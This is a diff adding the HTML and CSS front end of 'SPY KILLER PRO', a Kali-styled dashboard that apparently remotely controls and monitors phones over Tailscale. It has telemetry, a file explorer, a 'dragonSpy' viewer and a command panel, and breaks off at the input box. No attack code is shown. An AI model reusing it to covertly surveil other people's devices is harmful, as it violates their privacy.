@@ -1,0 +1,2291 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SPY KILLER PRO v2.9.5 — MATRIX COMMAND HUB</title>
+    <link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@400;700;900&display=swap"
+        rel="stylesheet">
+    <style>
+        :root {
+            --matrix: #00ff41;
+            --matrix-dim: #00aa2a;
+            --matrix-dark: rgba(0, 255, 65, 0.07);
+            --matrix-glow: 0 0 10px #00ff41, 0 0 20px rgba(0, 255, 65, 0.3);
+            --matrix-glow-sm: 0 0 6px rgba(0, 255, 65, 0.5);
+            --danger: #ff2222;
+            --bg: #000e00;
+            --border: rgba(0, 255, 65, 0.2);
+            --border-bright: rgba(0, 255, 65, 0.5);
+            --panel: rgba(0, 15, 0, 0.9);
+        }
+
+        /* FLEET STATUS INDICATORS */
+        .status-dot {
+            width: 7px;
+            height: 7px;
+            border-radius: 50%;
+            display: inline-block;
+        }
+
+        .active-pulse {
+            background: #00ff41;
+            box-shadow: 0 0 8px #00ff41;
+            animation: dot-pulse 1.5s infinite;
+        }
+
+        .dim-red {
+            background: #ff4444;
+            opacity: 0.4;
+            box-shadow: 0 0 5px #ff4444;
+        }
+
+        @keyframes dot-pulse {
+            0% {
+                transform: scale(1);
+                opacity: 1;
+            }
+
+            50% {
+                transform: scale(1.3);
+                opacity: 0.5;
+            }
+
+            100% {
+                transform: scale(1);
+                opacity: 1;
+            }
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            background: var(--bg);
+            color: var(--matrix);
+            font-family: 'Share Tech Mono', monospace;
+            height: 100vh;
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+            position: relative;
+        }
+
+        /* Scanline overlay */
+        body::before {
+            content: '';
+            position: fixed;
+            inset: 0;
+            background: repeating-linear-gradient(0deg, transparent, transparent 2px, rgba(0, 0, 0, 0.12) 2px, rgba(0, 0, 0, 0.12) 4px);
+            pointer-events: none;
+            z-index: 9999;
+        }
+
+        /* Atmospheric glow */
+        body::after {
+            content: '';
+            position: fixed;
+            inset: 0;
+            background:
+                radial-gradient(ellipse at 15% 50%, rgba(0, 60, 0, 0.4) 0%, transparent 55%),
+                radial-gradient(ellipse at 85% 20%, rgba(0, 40, 0, 0.3) 0%, transparent 50%);
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        /* ===== HEADER ===== */
+        header {
+            padding: 10px 25px;
+            background: rgba(0, 6, 0, 0.98);
+            border-bottom: 1px solid var(--border-bright);
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            z-index: 1000;
+            position: relative;
+            box-shadow: 0 0 30px rgba(0, 255, 65, 0.08);
+            height: 64px;
+        }
+
+        .nav-links {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+
+        .guide-link {
+            text-decoration: none;
+            color: var(--matrix);
+            border: 1px solid var(--matrix);
+            padding: 5px 12px;
+            border-radius: 3px;
+            font-size: 0.75rem;
+            letter-spacing: 1px;
+            font-family: 'Orbitron', sans-serif;
+            background: rgba(0, 255, 65, 0.04);
+            transition: all 0.3s;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+
+        .guide-link:hover {
+            background: rgba(0, 255, 65, 0.12);
+            box-shadow: 0 0 10px rgba(0, 255, 65, 0.2);
+        }
+
+        header::after {
+            content: '';
+            position: absolute;
+            bottom: -1px;
+            left: 0;
+            right: 0;
+            height: 1px;
+            background: linear-gradient(90deg, transparent 0%, var(--matrix) 50%, transparent 100%);
+            animation: header-scan 4s ease-in-out infinite;
+        }
+
+        @keyframes header-scan {
+
+            0%,
+            100% {
+                opacity: 0.3
+            }
+
+            50% {
+                opacity: 1
+            }
+        }
+
+        .logo {
+            font-family: 'Orbitron', sans-serif;
+            font-size: 1.2rem;
+            font-weight: 900;
+            letter-spacing: 5px;
+            color: var(--matrix);
+            text-shadow: var(--matrix-glow);
+            animation: logo-glitch 10s infinite;
+        }
+
+        @keyframes logo-glitch {
+
+            0%,
+            94%,
+            100% {
+                text-shadow: var(--matrix-glow);
+            }
+
+            95% {
+                text-shadow: -2px 0 #ff0055, 2px 0 #00ffff, var(--matrix-glow);
+            }
+
+            97% {
+                text-shadow: 2px 0 #ff0055, -2px 0 #00ffff;
+            }
+        }
+
+        .logo span {
+            font-weight: 400;
+            font-size: 0.75rem;
+            color: var(--matrix-dim);
+            letter-spacing: 3px;
+        }
+
+        .header-center {
+            font-size: 0.7rem;
+            color: var(--matrix-dim);
+            letter-spacing: 3px;
+            font-family: 'Share Tech Mono', monospace;
+        }
+
+        .status-pill {
+            padding: 5px 14px;
+            border-radius: 3px;
+            font-size: 0.72rem;
+            letter-spacing: 2px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-family: 'Share Tech Mono', monospace;
+            border: 1px solid;
+            transition: all 0.5s ease;
+        }
+
+        .online {
+            border-color: var(--matrix);
+            color: var(--matrix);
+            background: rgba(0, 255, 65, 0.07);
+            box-shadow: 0 0 12px rgba(0, 255, 65, 0.2) inset, 0 0 12px rgba(0, 255, 65, 0.1);
+            animation: pill-pulse 2s infinite;
+        }
+
+        .offline {
+            border-color: var(--danger);
+            color: var(--danger);
+            background: rgba(255, 34, 34, 0.05);
+        }
+
+        @keyframes pill-pulse {
+
+            0%,
+            100% {
+                opacity: 0.8
+            }
+
+            50% {
+                opacity: 1
+            }
+        }
+
+        .dot {
+            width: 6px;
+            height: 6px;
+            border-radius: 50%;
+            background: currentColor;
+        }
+
+        .dot.online-dot {
+            box-shadow: 0 0 6px currentColor;
+            animation: dot-blink 1.5s infinite;
+        }
+
+        @keyframes dot-blink {
+
+            0%,
+            100% {
+                opacity: 1
+            }
+
+            50% {
+                opacity: 0.3
+            }
+        }
+
+        .ts-pill {
+            padding: 5px 12px;
+            border-radius: 3px;
+            font-size: 0.7rem;
+            letter-spacing: 2px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-family: 'Share Tech Mono', monospace;
+            border: 1px solid rgba(100, 100, 255, 0.5);
+            color: #8888ff;
+            background: rgba(100, 100, 255, 0.07);
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+
+        @keyframes spin {
+            100% {
+                transform: rotate(360deg);
+            }
+        }
+
+        @keyframes tap-pulse {
+            0% {
+                transform: translate(-50%, -50%) scale(0.1);
+                opacity: 1;
+                border-width: 4px;
+            }
+
+            100% {
+                transform: translate(-50%, -50%) scale(2.5);
+                opacity: 0;
+                border-width: 1px;
+            }
+        }
+
+        @keyframes blink {
+
+            0%,
+            100% {
+                opacity: 1;
+            }
+
+            50% {
+                opacity: 0.3;
+            }
+        }
+
+        .ts-overlay {
+            display: none;
+            position: fixed;
+            top: 72px;
+            right: 25px;
+            width: 350px;
+            background: rgba(0, 10, 5, 0.98);
+            border: 1px solid rgba(0, 150, 255, 0.4);
+            border-radius: 4px;
+            z-index: 2000;
+            padding: 0;
+            box-shadow: 0 10px 40px rgba(0, 0, 0, 0.8);
+            backdrop-filter: blur(10px);
+        }
+
+        .ts-overlay.open {
+            display: block;
+        }
+
+        .ts-overlay-hdr {
+            font-family: 'Orbitron', sans-serif;
+            font-size: 0.55rem;
+            letter-spacing: 3px;
+            color: #00aaff;
+            padding: 8px 14px;
+            border-bottom: 1px solid rgba(0, 150, 255, 0.2);
+            background: rgba(0, 20, 50, 0.8);
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .ts-body {
+            padding: 12px 14px;
+            font-size: 0.75rem;
+        }
+
+        .ts-row {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 8px;
+            color: #5599cc;
+        }
+
+        .ts-row b {
+            color: #00aaff;
+        }
+
+        .ts-peer {
+            border: 1px solid rgba(0, 150, 255, 0.15);
+            border-radius: 3px;
+            padding: 6px 10px;
+            margin-bottom: 5px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            background: rgba(0, 100, 200, 0.04);
+        }
+
+        .ts-peer .ph {
+            font-size: 0.7rem;
+            color: #00aaff;
+        }
+
+        .ts-peer .pip {
+            font-size: 0.6rem;
+            color: #5599cc;
+        }
+
+        .ts-peer .status {
+            font-size: 0.55rem;
+            font-family: 'Orbitron', sans-serif;
+            letter-spacing: 1px;
+        }
+
+        .ts-peer .status.on {
+            color: #00ff41;
+        }
+
+        .ts-peer .status.off {
+            color: #555;
+        }
+
+        .ts-connect-btn {
+            background: rgba(0, 100, 200, 0.1);
+            border: 1px solid rgba(0, 150, 255, 0.4);
+            color: #00aaff;
+            font-family: 'Orbitron', sans-serif;
+            font-size: 0.5rem;
+            letter-spacing: 1px;
+            padding: 4px 8px;
+            cursor: pointer;
+            border-radius: 2px;
+        }
+
+        .ts-connect-btn:hover {
+            background: rgba(0, 170, 255, 0.2);
+        }
+
+        main {
+            flex: 1;
+            display: grid;
+            grid-template-columns: 255px 1fr 235px;
+            padding: 12px;
+            gap: 10px;
+            min-height: 0;
+            position: relative;
+            z-index: 1;
+        }
+
+        /* ===== PANEL ===== */
+        .panel {
+            background: var(--panel);
+            border: 1px solid var(--border);
+            border-radius: 3px;
+            position: relative;
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .panel::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 1px;
+            background: linear-gradient(90deg, transparent, var(--matrix) 50%, transparent);
+            opacity: 0.8;
+        }
+
+        .panel::after {
+            content: '';
+            position: absolute;
+            bottom: 0;
+            right: 0;
+            width: 10px;
+            height: 10px;
+            border-right: 1px solid rgba(0, 255, 65, 0.4);
+            border-bottom: 1px solid rgba(0, 255, 65, 0.4);
+        }
+
+        .panel-hdr {
+            padding: 7px 12px;
+            border-bottom: 1px solid var(--border);
+            font-family: 'Orbitron', sans-serif;
+            font-size: 0.55rem;
+            letter-spacing: 3px;
+            color: var(--matrix);
+            display: flex;
+            align-items: center;
+            gap: 7px;
+            background: rgba(0, 25, 0, 0.6);
+            flex-shrink: 0;
+        }
+
+        .ph-dot {
+            width: 5px;
+            height: 5px;
+            border-radius: 50%;
+            background: var(--matrix);
+            box-shadow: var(--matrix-glow-sm);
+            animation: blink 1.5s infinite;
+        }
+
+        @keyframes blink {
+
+            0%,
+            100% {
+                opacity: 1
+            }
+
+            50% {
+                opacity: 0.15
+            }
+        }
+
+        /* ===== SIDEBAR ===== */
+        .sidebar {
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+            overflow: hidden;
+        }
+
+        /* ===== TELEMETRY ===== */
+        .tele-body {
+            padding: 12px 13px;
+        }
+
+        .stat-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 3px;
+        }
+
+        .stat-label {
+            font-size: 0.6rem;
+            color: var(--matrix-dim);
+            letter-spacing: 1.5px;
+        }
+
+        .stat-val {
+            font-size: 0.78rem;
+            color: var(--matrix);
+            text-shadow: var(--matrix-glow-sm);
+        }
+
+        .prog-bar {
+            height: 3px;
+            background: rgba(0, 255, 65, 0.08);
+            border-radius: 1px;
+            overflow: hidden;
+            margin: 2px 0 10px;
+        }
+
+        .prog-fill {
+            height: 100%;
+            width: 0%;
+            background: linear-gradient(90deg, var(--matrix-dim), var(--matrix));
+            transition: width 1s ease;
+            box-shadow: 0 0 6px var(--matrix);
+        }
+
+        .stat-model {
+            margin-top: 8px;
+            padding-top: 8px;
+            border-top: 1px solid var(--border);
+            display: flex;
+            justify-content: space-between;
+        }
+
+        /* ===== ACTIONS ===== */
+        .actions-scroll {
+            flex: 1;
+            overflow-y: auto;
+            padding: 8px 8px 8px 12px;
+        }
+
+        .actions-scroll::-webkit-scrollbar {
+            width: 3px;
+        }
+
+        .actions-scroll::-webkit-scrollbar-thumb {
+            background: var(--border);
+        }
+
+        .cat-lbl {
+            font-family: 'Orbitron', sans-serif;
+            font-size: 0.48rem;
+            letter-spacing: 2px;
+            color: var(--matrix);
+            padding: 8px 2px 4px;
+            border-bottom: 1px solid var(--border);
+            margin-bottom: 5px;
+            text-shadow: var(--matrix-glow-sm);
+        }
+
+        .cat-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 4px;
+            margin-bottom: 10px;
+        }
+
+        .cmd-btn {
+            background: transparent;
+            border: 1px solid rgba(0, 255, 65, 0.08);
+            border-radius: 2px;
+            padding: 6px 6px 6px 8px;
+            text-align: left;
+            cursor: pointer;
+            transition: all 0.12s ease;
+            display: flex;
+            flex-direction: column;
+            gap: 2px;
+        }
+
+        .cmd-btn:hover {
+            background: rgba(0, 255, 65, 0.08);
+            border-color: var(--matrix);
+            box-shadow: 0 0 8px rgba(0, 255, 65, 0.2) inset;
+        }
+
+        .cmd-btn:active {
+            transform: scale(0.96);
+        }
+
+        .cmd-btn .cid {
+            font-size: 0.5rem;
+            color: var(--matrix-dim);
+        }
+
+        .cmd-btn .cname {
+            font-size: 0.66rem;
+            color: var(--matrix);
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis;
+        }
+
+        /* ===== CONTENT AREA ===== */
+        .content-area {
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+            min-height: 0;
+        }
+
+        .terminal-panel {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            min-height: 0;
+        }
+
+        .terminal {
+            flex: 1;
+            background: linear-gradient(rgba(0, 4, 0, 0.5), rgba(0, 4, 0, 0.5)), url('kali_bg.png') no-repeat center center;
+            background-size: 130%;
+            background-position: center 30%;
+            padding: 14px 16px;
+            font-family: 'Share Tech Mono', monospace;
+            font-size: 0.8rem;
+            overflow-y: auto;
+            line-height: 1.7;
+            min-height: 0;
+            position: relative;
+        }
+
+        .terminal::-webkit-scrollbar {
+            width: 4px;
+        }
+
+        .terminal::-webkit-scrollbar-thumb {
+            background: rgba(0, 255, 65, 0.15);
+        }
+
+        .line {
+            margin-bottom: 1px;
+            color: #2acc38;
+        }
+
+        .line.success {
+            color: var(--matrix);
+            text-shadow: 0 0 8px rgba(0, 255, 65, 0.3);
+        }
+
+        .line.error {
+            color: var(--danger);
+        }
+
+        .line.cmd-text {
+            color: #6eff7c;
+        }
+
+        /* Tactical PiP Mode */
+        #dragonSpy.pip {
+            width: 320px !important;
+            height: 520px !important;
+            top: auto !important;
+            left: auto !important;
+            bottom: 20px !important;
+            right: 20px !important;
+            transform: none !important;
+            z-index: 9999 !important;
+            box-shadow: 0 0 30px rgba(0, 255, 65, 0.5);
+            border-width: 1px;
+            pointer-events: auto;
+        }
+
+        #dragonSpy.pip #spyTitle {
+            font-size: 0.5rem;
+            letter-spacing: 1px;
+        }
+
+        #dragonSpy.pip .hud-btns button {
+            padding: 2px 6px;
+            font-size: 0.5rem;
+        }
+
+        #dragonSpy.pip #spyMeta {
+            display: none;
+        }
+
+        /* ===== FILE EXPLORER OVERLAY ===== */
+        .explorer-overlay {
+            position: fixed;
+            inset: 0;
+            background: rgba(0, 0, 0, 0.9);
+            z-index: 10000;
+            display: none;
+            flex-direction: column;
+            padding: 2.5rem;
+            backdrop-filter: blur(8px);
+        }
+
+        .explorer-hdr {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 1px solid var(--matrix);
+            padding-bottom: 15px;
+            margin-bottom: 20px;
+        }
+
+        .explorer-title {
+            font-family: 'Orbitron', sans-serif;
+            font-size: 1.2rem;
+            color: var(--matrix);
+            letter-spacing: 3px;
+        }
+
+        .explorer-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(130px, 1fr));
+            gap: 15px;
+            overflow-y: auto;
+            flex: 1;
+        }
+
+        .file-item {
+            background: rgba(0, 255, 65, 0.05);
+            border: 1px solid rgba(0, 255, 65, 0.15);
+            padding: 15px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 10px;
+            cursor: pointer;
+            transition: all 0.2s;
+            text-align: center;
+        }
+
+        .file-item:hover {
+            background: rgba(0, 255, 65, 0.15);
+            border-color: var(--matrix);
+            transform: translateY(-3px);
+        }
+
+        .file-icon {
+            font-size: 2.5rem;
+        }
+
+        .file-name {
+            font-size: 0.72rem;
+            word-break: break-all;
+            color: var(--matrix);
+        }
+
+        .file-item.folder {
+            border-left: 4px solid var(--matrix);
+        }
+
+        .close-explorer {
+            color: var(--danger);
+            cursor: pointer;
+            font-family: 'Orbitron';
+            font-size: 0.8rem;
+            border: 1px solid var(--danger);
+            padding: 5px 15px;
+        }
+
+        .input-panel {
+            background: rgba(0, 15, 0, 0.9);
+            border: 1px solid var(--border);
+            padding: 10px 18px;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            position: relative;
+            box-shadow: 0 -5px 15px rgba(0, 0, 0, 0.5);
+            border-radius: 3px;
+        }
+
+        .input-panel::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 25%;
+            right: 25%;
+            height: 1px;
+            background: linear-gradient(90deg, transparent, var(--matrix), transparent);
+            opacity: 0.6;
+        }
+
+        .prompt-sym {
+            color: var(--matrix);
+            font-size: 1rem;
+            text-shadow: var(--matrix-glow-sm);
+        }
+
+        .input-panel input {
+            flex: 1;
+            background: transparent;
+            border: none;
+            outline: none;
+            color: var(--matrix);
+            font-family: 'Share Tech Mono', monospace;
+            font-size: 0.83rem;
+            caret-color: var(--matrix);
+            text-align: right;
+            padding-right: 15px;
+        }
+
+        .input-panel input::placeholder {
+            color: rgba(0, 255, 65, 0.25);
+        }
+
+        .btn-exec {
+            background: rgba(0, 255, 65, 0.08);
+            color: var(--matrix);
+            border: 1px solid var(--matrix);
+            padding: 6px 16px;
+            border-radius: 2px;
+            font-family: 'Orbitron', sans-serif;
+            font-size: 0.55rem;
+            letter-spacing: 2px;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+
+        .btn-exec:hover {
+            background: rgba(0, 255, 65, 0.18);
+            box-shadow: var(--matrix-glow);
+        }
+
+        /* ===== FLEET HISTORY ===== */
+        .fleet-scroll {
+            flex: 1;
+            overflow-y: auto;
+            padding: 8px;
+            display: flex;
+            flex-direction: column;
+            gap: 6px;
+        }
+
+        .fleet-scroll::-webkit-scrollbar {
+            width: 3px;
+        }
+
+        .fleet-scroll::-webkit-scrollbar-thumb {
+            background: var(--border);
+        }
+
+        .history-item {
+            border: 1px solid var(--border);
+            border-radius: 2px;
+            padding: 7px 9px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            transition: all 0.15s;
+            background: rgba(0, 255, 65, 0.01);
+            gap: 6px;
+        }
+
+        .history-item:hover {
+            border-color: var(--matrix);
+            background: var(--matrix-dark);
+        }
+
+        .history-item .info {
+            display: flex;
+            flex-direction: column;
+            gap: 2px;
+            overflow: hidden;
+            min-width: 0;
+        }
+
+        .history-item .model {
+            font-size: 0.72rem;
+            color: var(--matrix);
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis;
+        }
+
+        .history-item .sn {
+            font-size: 0.57rem;
+            color: var(--matrix-dim);
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis;
+        }
+
+        .history-item button {
+            background: transparent;
+            border: 1px solid var(--matrix-dim);
+            color: var(--matrix);
+            padding: 3px 7px;
+            border-radius: 2px;
+            font-family: 'Orbitron', sans-serif;
+            font-size: 0.48rem;
+            letter-spacing: 1px;
+            cursor: pointer;
+            flex-shrink: 0;
+            transition: all 0.15s;
+        }
+
+        .history-item button:hover {
+            border-color: var(--matrix);
+            background: rgba(0, 255, 65, 0.12);
+            box-shadow: var(--matrix-glow-sm);
+        }
+
+        .btn-clr {
+            margin: 6px 8px 8px;
+            background: transparent;
+            border: 1px solid rgba(255, 34, 34, 0.2);
+            color: rgba(255, 34, 34, 0.5);
+            font-family: 'Orbitron', sans-serif;
+            font-size: 0.48rem;
+            letter-spacing: 1px;
+            padding: 5px;
+            cursor: pointer;
+            border-radius: 2px;
+            flex-shrink: 0;
+            transition: all 0.2s;
+        }
+
+        .btn-clr:hover {
+            border-color: var(--danger);
+            color: var(--danger);
+        }
+
+        .no-hist {
+            font-size: 0.6rem;
+            color: rgba(0, 255, 65, 0.18);
+            text-align: center;
+            padding: 25px 10px;
+            letter-spacing: 1px;
+            line-height: 2;
+        }
+
+        /* ===== MOBILE RESPONSIVE ===== */
+        @media (max-width: 768px) {
+            body {
+                font-size: 11px;
+            }
+
+            header {
+                padding: 8px 12px;
+            }
+
+            .logo {
+                font-size: 0.9rem;
+                letter-spacing: 2px;
+            }
+
+            .header-center {
+                display: none;
+            }
+
+            .status-pill {
+                font-size: 0.6rem;
+                padding: 4px 8px;
+                letter-spacing: 1px;
+            }
+
+            .ts-pill {
+                font-size: 0.6rem;
+                padding: 4px 8px;
+            }
+
+            main {
+                grid-template-columns: 1fr;
+                grid-template-rows: auto 1fr auto;
+                padding: 8px;
+                gap: 8px;
+                overflow-y: auto;
+            }
+
+            /* On mobile: show left sidebar collapsed, terminal center, fleet right hidden */
+            .sidebar:first-child {
+                display: flex;
+                flex-direction: row;
+                flex-wrap: nowrap;
+                gap: 8px;
+                overflow-x: auto;
+                overflow-y: hidden;
+                min-height: unset;
+            }
+
+            .sidebar:first-child .panel:first-child {
+                min-width: 200px;
+                flex-shrink: 0;
+            }
+
+            .sidebar:first-child .panel:last-child {
+                flex: 1;
+                min-width: 200px;
+            }
+
+            /* Hide fleet history on mobile (accessible via button) */
+            .sidebar:last-child {
+                display: none;
+            }
+
+            .content-area {
+                min-height: 55vh;
+            }
+
+            .terminal {
+                font-size: 0.75rem;
+                padding: 10px;
+            }
+
+            .input-panel {
+                padding: 8px 10px;
+            }
+
+            .input-panel input {
+                font-size: 0.75rem;
+            }
+
+            .btn-exec {
+                padding: 5px 12px;
+                font-size: 0.5rem;
+            }
+
+            .cat-grid {
+                grid-template-columns: 1fr 1fr 1fr;
+            }
+
+            .cmd-btn .cname {
+                font-size: 0.58rem;
+            }
+
+            .panel-hdr {
+                font-size: 0.5rem;
+                padding: 6px 10px;
+            }
+
+            .tele-body {
+                padding: 8px 10px;
+            }
+
+            .stat-label {
+                font-size: 0.58rem;
+            }
+
+            .stat-val {
+                font-size: 0.72rem;
+            }
+
+            .ts-overlay {
+                width: calc(100vw - 20px);
+                right: 10px;
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <header>
+        <div class="logo" style="display:flex;align-items:center;gap:10px;">
+            <!-- Kali Linux Dragon SVG Logo -->
+            <svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 100 100"
+                style="filter:drop-shadow(0 0 6px #00ff41);flex-shrink:0;">
+                <!-- Dragon body -->
+                <ellipse cx="50" cy="58" rx="22" ry="28" fill="#00cc33" opacity="0.9" />
+                <!-- Dragon head -->
+                <ellipse cx="50" cy="28" rx="16" ry="14" fill="#00ff41" />
+                <!-- Snout -->
+                <ellipse cx="50" cy="38" rx="8" ry="5" fill="#00cc33" />
+                <!-- Left horn -->
+                <polygon points="36,20 30,5 40,18" fill="#00ff41" />
+                <!-- Right horn -->
+                <polygon points="64,20 70,5 60,18" fill="#00ff41" />
+                <!-- Left eye -->
+                <ellipse cx="43" cy="25" rx="3" ry="3.5" fill="#000" />
+                <ellipse cx="43" cy="24" rx="1.2" ry="1.5" fill="#ff0000" opacity="0.8" />
+                <!-- Right eye -->
+                <ellipse cx="57" cy="25" rx="3" ry="3.5" fill="#000" />
+                <ellipse cx="57" cy="24" rx="1.2" ry="1.5" fill="#ff0000" opacity="0.8" />
+                <!-- Nostrils -->
+                <ellipse cx="46.5" cy="39" rx="1.2" ry="0.8" fill="#003300" />
+                <ellipse cx="53.5" cy="39" rx="1.2" ry="0.8" fill="#003300" />
+                <!-- Left wing -->
+                <polygon points="28,50 5,35 15,65" fill="#009922" opacity="0.85" />
+                <line x1="28" y1="50" x2="5" y2="35" stroke="#00ff41" stroke-width="0.8" />
+                <line x1="28" y1="50" x2="15" y2="65" stroke="#00ff41" stroke-width="0.8" />
+                <line x1="10" y1="45" x2="28" y2="50" stroke="#00ff41" stroke-width="0.5" opacity="0.5" />
+                <!-- Right wing -->
+                <polygon points="72,50 95,35 85,65" fill="#009922" opacity="0.85" />
+                <line x1="72" y1="50" x2="95" y2="35" stroke="#00ff41" stroke-width="0.8" />
+                <line x1="72" y1="50" x2="85" y2="65" stroke="#00ff41" stroke-width="0.8" />
+                <line x1="90" y1="45" x2="72" y2="50" stroke="#00ff41" stroke-width="0.5" opacity="0.5" />
+                <!-- Tail -->
+                <path d="M60,82 Q75,90 80,98" stroke="#00ff41" stroke-width="3" fill="none" stroke-linecap="round" />
+                <polygon points="80,98 76,91 84,90" fill="#00ff41" />
+                <!-- Belly scales -->
+                <ellipse cx="50" cy="60" rx="10" ry="14" fill="#004411" opacity="0.5" />
+            </svg>
+            <div style="display:flex;flex-direction:column;line-height:1.1;">
+                <span
+                    style="font-family:'Orbitron',sans-serif;font-size:1rem;font-weight:900;letter-spacing:4px;color:#00ff41;text-shadow:0 0 10px #00ff41,0 0 20px rgba(0,255,65,0.5);">SPY
+                    KILLER</span>
+                <span
+                    style="font-family:'Orbitron',sans-serif;font-size:0.45rem;letter-spacing:3px;color:#00aa2a;">v2.9.5
+                    PRO // MATRIX HUB</span>
+            </div>
+        </div>
+        <div class="header-center" id="clockDisplay">MATRIX COMMAND HUB // INITIALIZING...</div>
+        <div style="display:flex; align-items:center; gap:10px;">
+            <div id="globalPill" class="ts-pill"
+                style="border-color:rgba(255,215,0,0.4); color:#ffd700; cursor:pointer;" onclick="copyGlobalLink()">
+                <div class="ts-dot" style="background:#ffd700;"></div>
+                <span id="globalText">GLOBAL: OFFLINE</span>
+            </div>
+            <div id="spyLinkBox" class="ts-pill"
+                style="border-color:rgba(0,255,255,0.4); color:#00ffff; display:none; cursor:pointer;"
+                onclick="copyGlobalLink()">
+                <div class="ts-dot" style="background:#00ffff;"></div>
+                <span id="spyLinkText">🕸️ SPY_LINK: READY</span>
+            </div>
+            <div id="tsPill" class="ts-pill" onclick="toggleTsPanel()">
+                <div class="ts-dot"></div>
+                <span id="tsText">TAILSCALE</span>
+            </div>
+            <div id="syscronPill" class="ts-pill" style="border-color:rgba(0,255,65,0.4); color:#00ff41;">
+                <div class="ts-dot" style="background:#00ff41; box-shadow:0 0 5px #00ff41;"></div>
+                <span>SYSCRON: OK</span>
+            </div>
+            <div class="nav-links">
+                <a href="/SpyKiller_v295_Guide.html" target="_blank" class="guide-link">📘 GUIDE v2.9.5</a>
+                <div class="status-pill online" id="statusPill">
+                    <div class="dot online-dot" id="dot"></div>
+                    <span id="statusText">SCANNING FLEET...</span>
+                </div>
+            </div>
+    </header>
+
+    <!-- FILE EXPLORER OVERLAY -->
+    <div class="explorer-overlay" id="explorer">
+        <div class="explorer-hdr">
+            <span class="explorer-title">DRAGON_EYE // FILE EXPLORER</span>
+            <span class="close-explorer" onclick="closeExplorer()">CLOSE [X]</span>
+        </div>
+        <div class="explorer-grid" id="explorerGrid"></div>
+    </div>
+    <!-- TAILSCALE PANEL -->
+    <div class="ts-overlay" id="tsOverlay">
+        <div class="ts-overlay-hdr">
+            <span>🔵 TAILSCALE_NETWORK</span>
+            <span id="tsMyIp" style="color:#5599cc;">LOADING...</span>
+        </div>
+        <div class="ts-body">
+            <div class="ts-row"><span>PC IP (Tailscale)</span><b id="tsMyIpVal">---</b></div>
+            <div class="ts-row"><span>Peers Aktif</span><b id="tsPeerCount">0</b></div>
+            <div
+                style="margin-top:10px; font-family: Orbitron; font-size:0.5rem; letter-spacing:2px; color:#5599cc; margin-bottom:6px;">
+                FLEET DEVICES:</div>
+            <div id="tsPeerList">
+                <div style="font-size:0.65rem; color:var(--matrix-dim);">Mencari perangkat...</div>
+            </div>
+            <div style="margin-top:10px; border-top:1px solid rgba(0,150,255,0.15); padding-top:10px;">
+                <div style="font-size:0.65rem; color:#5599cc; margin-bottom:4px;">💡 Ketik IP Tailscale HP (100.x.x.x)
+                    di #2 atau #81 untuk connect</div>
+            </div>
+        </div>
+    </div>
+
+    <main>
+        <!-- LEFT: TELEMETRY + ACTIONS -->
+        <div class="sidebar">
+            <div class="panel" style="flex-shrink:0;">
+                <div class="panel-hdr">
+                    <div class="ph-dot"></div>TELEMETRY_FEED
+                </div>
+                <div class="tele-body">
+                    <div class="stat-row">
+                        <span class="stat-label">BATTERY</span>
+                        <span id="batVal" class="stat-val">0%</span>
+                    </div>
+                    <div class="prog-bar">
+                        <div id="batFill" class="prog-fill"></div>
+                    </div>
+
+                    <div class="stat-row">
+                        <span class="stat-label">RAM USAGE</span>
+                        <span id="memVal" class="stat-val">0%</span>
+                    </div>
+                    <div class="prog-bar">
+                        <div id="memFill" class="prog-fill" style="background:linear-gradient(90deg,#006622,#00cc44);">
+                        </div>
+                    </div>
+
+                    <div class="stat-model">
+                        <span class="stat-label">DEVICE MODEL</span>
+                        <span id="modelVal" class="stat-val">---</span>
+                    </div>
+                </div>
+            </div>
+
+            <div class="panel" style="flex:1; min-height:0;">
+                <div class="panel-hdr">
+                    <div class="ph-dot"></div>QUICK_ACTIONS // 133 CMDS
+                </div>
+                <div class="actions-scroll" id="quickCmds"></div>
+            </div>
+        </div>
+
+        <!-- CENTER: TERMINAL -->
+        <div class="content-area">
+            <div class="terminal-panel panel">
+                <div class="panel-hdr">
+                    <div class="ph-dot"></div>ANALYTICS_CONSOLE // SECURE_LINK
+                </div>
+                <div class="terminal" id="terminal">
+                    <div class="line">> PHANTOM DROID v2.9.5 PRO ACTIVE...</div>
+                    <div class="line success">> MATRIX HUB READY. AWAITING DEVICE CONNECTION.</div>
+                </div>
+            </div>
+            <div class="input-panel">
+                <span class="prompt-sym">▶</span>
